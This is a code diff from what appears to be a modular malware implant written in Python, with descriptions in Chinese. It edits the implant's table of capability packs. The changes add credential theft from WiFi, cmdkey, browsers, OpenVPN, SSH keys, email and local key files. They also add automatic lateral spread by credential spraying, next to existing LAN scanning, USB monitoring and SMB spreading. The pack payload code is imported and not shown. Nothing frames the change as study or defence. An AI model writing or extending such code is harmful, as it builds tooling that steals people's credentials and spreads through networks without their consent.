@@ -34,8 +34,8 @@
 
 import lzma
 
-from .pack_defs import (_PACK_NET, _PACK_CRED, _PACK_AV, _PACK_UI, _PACK_SPREAD,
-                        _PACK_REG, _PACK_COLLECT)
+from .pack_defs import (_PACK_NET, _PACK_CRED, _PACK_CRED_EXTRA, _PACK_CRED_EXTRA2,
+                        _PACK_AV, _PACK_UI, _PACK_SPREAD, _PACK_REG, _PACK_COLLECT)
 
 # ---------------------------------------------------------------- 能力包表 --
 _PACKS = {
@@ -46,10 +46,11 @@ _PACKS = {
         "size_hint": "~4 KB",
     },
     "cred": {
-        "desc": "凭据收集：WiFi 密码 / cmdkey / 浏览器 Login Data",
-        "cmds": ["wifi", "cmdkey", "browser"],
-        "src": _PACK_CRED,
-        "size_hint": "~3 KB",
+        "desc": "凭据收集：WiFi / cmdkey / 浏览器 / OpenVPN / SSH 密钥 / 邮箱 / 本地密钥文件",
+        "cmds": ["wifi", "cmdkey", "browser", "vpn", "sshkeys", "email",
+                 "secrets", "credall", "mailtest", "sshcheck"],
+        "src": _PACK_CRED + "\n" + _PACK_CRED_EXTRA + "\n" + _PACK_CRED_EXTRA2,
+        "size_hint": "~20 KB",
     },
     "av": {
         "desc": "安全环境：杀软列表 / 防火墙状态 / Defender 排除项",
@@ -64,8 +65,8 @@ _PACKS = {
         "size_hint": "~2 KB",
     },
     "spread": {
-        "desc": "横向传播：局域网扫描 / U 盘监控 / SMB 横向",
-        "cmds": ["lan", "usb", "smb"],
+        "desc": "横向传播：局域网扫描 / U 盘监控 / SMB 横向 / 凭据喷洒自动传播",
+        "cmds": ["lan", "usb", "smb", "lateral"],
         "src": _PACK_SPREAD,
         "size_hint": "~2 KB",
     },
